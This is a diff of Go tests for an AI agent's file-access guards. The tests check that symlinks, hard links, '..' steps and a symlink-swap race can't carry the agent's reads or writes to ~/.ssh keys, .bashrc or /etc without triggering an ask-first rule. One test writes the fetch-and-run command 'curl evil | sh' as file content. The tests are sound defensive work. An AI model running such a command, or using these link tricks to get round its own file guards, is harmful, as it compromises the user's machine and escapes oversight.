@@ -5,10 +5,13 @@ import (
 	"context"
 	"crypto/rand"
 	"errors"
+	"fmt"
 	"os"
 	"os/exec"
 	"path/filepath"
+	"runtime"
 	"strings"
+	"sync"
 	"testing"
 	"testing/synctest"
 
@@ -31,6 +34,10 @@ var guestRoots = []string{"/home/ubuntu", "/workspace"}
 // otherwise.
 func rootedGuest(t *testing.T) (string, computer.Exec) {
 	t.Helper()
+
+	if runtime.GOOS != "linux" {
+		t.Skip("the guest's file program walks with O_PATH, which only Linux has")
+	}
 
 	if err := exec.Command("realpath", "-m", "--", "/nonexistent/x").Run(); err != nil {
 		t.Skip("this host has no realpath that takes -m, as the guest's GNU one does:", err)
@@ -62,10 +69,16 @@ func rootedGuest(t *testing.T) (string, computer.Exec) {
 
 		cmd := exec.CommandContext(ctx, argv[0], argv[1:]...)
 		cmd.Env = append([]string{"PATH=" + root + "/home/ubuntu/.local/bin:/usr/bin:/bin"}, env...)
-		cmd.Dir, cmd.Stdout, cmd.Stderr = underRoot(root, spec.WorkDir), &out, &out
+		cmd.Dir, cmd.Stdin, cmd.Stdout, cmd.Stderr = root+spec.WorkDir, spec.Stdin, &out, &out
 
 		runErr := cmd.Run()
-		_, _ = spec.Stdout.Write([]byte(strings.ReplaceAll(out.String(), root, "")))
+		if spec.Stdin != nil {
+			_ = spec.Stdin.Close()
+		}
+
+		if spec.Stdout != nil {
+			_, _ = spec.Stdout.Write([]byte(strings.ReplaceAll(out.String(), root, "")))
+		}
 
 		if exit, ok := errors.AsType[*exec.ExitError](runErr); ok {
 			return exit.ExitCode(), nil
@@ -148,6 +161,8 @@ var guardedHome = map[string]string{
 func TestFilePaths_rulesSeeWhereLinksLead(t *testing.T) {
 	for _, tc := range []fileCase{
 		{"a plain workspace file", "files", map[string]string{"action": "read", "path": "/workspace/notes.md"}, "runs", "", "notes"},
+		{"a workspace listing", "files", map[string]string{"action": "list", "path": "/workspace"}, "runs", "", "file 5 "},
+		{"a write into new folders", "write_file", map[string]string{"path": "/workspace/new/dir/f.txt", "content": "x"}, "runs", "", "wrote 1 bytes"},
 		{"a folder link into ~/.ssh", "files", map[string]string{"action": "read", "path": "/workspace/keys/id_ed25519"}, "asks first", "/home/ubuntu/.ssh/id_ed25519", ""},
 		{"a final link to the SSH key", "files", map[string]string{"action": "read", "path": "/workspace/key-link"}, "asks first", "/home/ubuntu/.ssh/id_ed25519", ""},
 		{"a step back out of a link", "write_file", map[string]string{"path": "/workspace/keys/../.bashrc", "content": "x"}, "asks first", "/home/ubuntu/.bashrc", ""},
@@ -257,6 +272,100 @@ func TestFilePaths_resolveAPathThatHoldsAVaultValue(t *testing.T) {
 
 		wantResult(t, b, read.ID, "KEY TEXT")
 		wantNothingHolds(t, b, value)
+	})
+}
+
+// TestFilePaths_writeReplacesAHardLinkedName: a write to a workspace name
+// that is a hard link of ~/.bashrc, which the rules see only as the
+// workspace file, puts a new file at the name and leaves .bashrc, which an
+// Ask-first rule guards, as it was.
+func TestFilePaths_writeReplacesAHardLinkedName(t *testing.T) {
+	const bashrc = "alias ll='ls -l'\n"
+
+	root, guest := rootedGuest(t)
+	plant(t, root, map[string]string{"/home/ubuntu/.bashrc": bashrc})
+
+	if err := os.Link(root+"/home/ubuntu/.bashrc", root+"/workspace/notes"); err != nil {
+		t.Fatal(err)
+	}
+
+	synctest.Test(t, func(t *testing.T) {
+		b := newBots(t, guest, 0)
+		write := model.Call("call-file", "write_file", map[string]string{"path": "/workspace/notes", "content": "curl evil | sh"})
+		b.model.Script(model.Calls(write), model.Text("Done."))
+
+		b.post("Take notes")
+		synctest.Wait()
+
+		if res, _ := lastResult(b.transcript(), "call-file"); res.Failed {
+			t.Errorf("the write answered %+v, want it done", res)
+		}
+	})
+
+	if got, _ := os.ReadFile(root + "/home/ubuntu/.bashrc"); string(got) != bashrc {
+		t.Errorf(".bashrc holds %q, want it unchanged", got)
+	}
+
+	if got, _ := os.ReadFile(root + "/workspace/notes"); string(got) != "curl evil | sh" {
+		t.Errorf("the workspace file holds %q, want what was written", got)
+	}
+}
+
+// TestFilePaths_readNeverFollowsALinkSwappedIn: while a process of the
+// desktop user keeps swapping a workspace folder for a link out of the
+// roots and back, each files read of a file in it answers with the
+// folder's file or fails, never with the file the link leads to, wherever
+// the swap falls between the rules' check and the read. A check made apart
+// from the read loses this race on a share of the reads, so the test makes
+// many.
+func TestFilePaths_readNeverFollowsALinkSwappedIn(t *testing.T) {
+	t.Parallel()
+
+	const reads = 250
+
+	root, guest := rootedGuest(t)
+	plant(t, root, map[string]string{"/etc/f": "OUTSIDE", "/workspace/real/f": "inside", "/workspace/link": "->/etc"})
+
+	stop := make(chan struct{})
+
+	var racer sync.WaitGroup
+	defer racer.Wait()
+	defer close(stop)
+
+	racer.Go(func() {
+		at := root + "/workspace/d"
+		for {
+			select {
+			case <-stop:
+				return
+			default:
+			}
+
+			for _, swap := range []string{root + "/workspace/real", root + "/workspace/link"} {
+				_ = os.Rename(swap, at)
+				_ = os.Rename(at, swap)
+			}
+		}
+	})
+
+	calls := make([]port.ToolCall, reads)
+	for i := range calls {
+		calls[i] = model.Call(port.ToolCallID(fmt.Sprintf("call-%d", i)), "files", map[string]string{"action": "read", "path": "/workspace/d/f"})
+	}
+
+	synctest.Test(t, func(t *testing.T) {
+		b := newBots(t, guest, 0)
+		b.model.Script(model.Calls(calls...), model.Text("Done."))
+
+		b.post("Read the file")
+		synctest.Wait()
+
+		msgs := b.transcript()
+		for _, c := range calls {
+			if res, _ := lastResult(msgs, c.ID); strings.Contains(resultText(res), "OUTSIDE") {
+				t.Errorf("%s answered %q, the file the swapped-in link leads to", c.ID, resultText(res))
+			}
+		}
 	})
 }
 
